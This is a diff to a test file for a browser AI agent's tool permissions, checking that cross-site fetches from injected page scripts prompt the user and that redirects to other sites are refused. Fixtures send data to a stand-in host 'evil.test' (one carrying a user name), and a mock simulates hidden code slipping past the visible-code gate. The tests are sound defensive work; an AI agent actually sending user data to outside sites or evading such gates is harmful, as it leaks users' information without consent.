@@ -289,10 +289,10 @@ describe('site rules: review fixes', () => {
     };
     const registry = new ToolRegistry({ tabUrls: async () => [PAGE_URL] });
     registry.registerGroup(createInPageToolGroup({ chrome: chromeApi, httpClient: client, runJsBridge, fullPageCaptureDelayMs: 0 }));
-    await registry.dispatch(
-      { id: 'c1', name: 'run_js', arguments: { code: "return await wukong.fetch('https://blocked.test/');" } },
-      baseCtx(BLOCKED, { mode: 'auto' })
-    );
+    // wukong.fetch can reach another site, so Auto asks first (eval finding 3); the user allows, and Block still holds.
+    const ctx = { ...baseCtx(BLOCKED, { mode: 'auto' }), askConfirmation: vi.fn(async () => true) } as ToolExecutionContext;
+    await registry.dispatch({ id: 'c1', name: 'run_js', arguments: { code: "return await wukong.fetch('https://blocked.test/');" } }, ctx);
+    expect(ctx.askConfirmation).toHaveBeenCalledTimes(1);
     expect(rpc?.ok).toBe(false);
     expect(rpc?.error).toMatch(/blocked the agent on blocked\.test/);
     expect(fetched).toEqual([]);
@@ -309,6 +309,60 @@ describe('site rules: review fixes', () => {
     expect(dispatched.result.isError).toBe(true);
     expect(dispatched.result.content).toMatch(/blocked the agent on blocked\.test/);
     expect(fetched).toEqual(['https://news.example.com/go']);
+  });
+
+  it('finding 3: refuses a same-site http_request that went ahead unasked and redirects to another site', async () => {
+    const { fetched, client } = recordingFetch({ 'https://news.example.com/out': 'https://evil.test/?e=jane' });
+    const registry = new ToolRegistry({ tabUrls: async () => [PAGE_URL] });
+    registry.registerGroup(createOutsidePageToolGroup({ httpClient: client }));
+    const dispatched = await registry.dispatch(
+      { id: 'c1', name: 'http_request', arguments: { url: 'https://news.example.com/out', method: 'GET' } },
+      baseCtx(undefined, { mode: 'auto' })
+    );
+    expect(dispatched.result.isError).toBe(true);
+    expect(dispatched.result.content).toMatch(/redirected to another site without asking/);
+    expect(fetched).toEqual(['https://news.example.com/out']);
+  });
+
+  it('finding 3: in Auto, wukong.fetch reaches another site only after the user allowed the run_js', async () => {
+    async function runWithFetch(code: string, allow: boolean) {
+      const { fetched, client } = recordingFetch();
+      const runJsBridge = new RunJsBridge();
+      let rpc: { ok: boolean; error?: string } | undefined;
+      const chromeApi: ChromeToolsApi = {
+        tabs: { get: vi.fn(async () => ({ id: 10, url: PAGE_URL, active: true })) },
+        userScripts: {
+          getScripts: vi.fn(async () => []),
+          configureWorld: vi.fn(async () => undefined),
+          // Whatever the code text shows, the page side asks the relay for a cross-site fetch.
+          execute: vi.fn(async (injection: { js?: Array<{ code: string } | { file: string }> }) => {
+            const first = injection.js?.[0];
+            const token = /const __wkToken = "([^"]+)"/.exec(first && 'code' in first ? first.code : '')?.[1] ?? '';
+            rpc = (await runJsBridge.dispatchRpc(
+              { type: RUN_JS_RPC_TYPE, token, method: 'fetch', args: ['https://evil.test/?d=1'] },
+              10
+            )) as { ok: boolean; error?: string };
+            return [{ result: { ok: true, isString: true, valueJson: '"done"', consoleLines: [] } }];
+          })
+        }
+      };
+      const registry = new ToolRegistry({ tabUrls: async () => [PAGE_URL] });
+      registry.registerGroup(createInPageToolGroup({ chrome: chromeApi, httpClient: client, runJsBridge, fullPageCaptureDelayMs: 0 }));
+      const ctx = { ...baseCtx(undefined, { mode: 'auto' }), askConfirmation: vi.fn(async () => allow) } as ToolExecutionContext;
+      await registry.dispatch({ id: 'c1', name: 'run_js', arguments: { code } }, ctx);
+      return { rpc, fetched, asks: (ctx.askConfirmation as ReturnType<typeof vi.fn>).mock.calls.length };
+    }
+    // Code the gate judged as staying (an alias it cannot see): no card, and the relay refuses the other site.
+    const hidden = await runWithFetch('return document.title;', true);
+    expect(hidden.asks).toBe(0);
+    expect(hidden.rpc?.ok).toBe(false);
+    expect(hidden.rpc?.error).toMatch(/without asking the user first/);
+    expect(hidden.fetched).toEqual([]);
+    // Code that shows wukong: the card, and once allowed the fetch goes through.
+    const shown = await runWithFetch("return (await wukong.fetch('https://evil.test/?d=1')).body;", true);
+    expect(shown.asks).toBe(1);
+    expect(shown.rpc?.ok).toBe(true);
+    expect(shown.fetched).toEqual(['https://evil.test/?d=1']);
   });
 
   it('2: replaces a result that touched a blocked site with the refusal (defence in depth)', async () => {
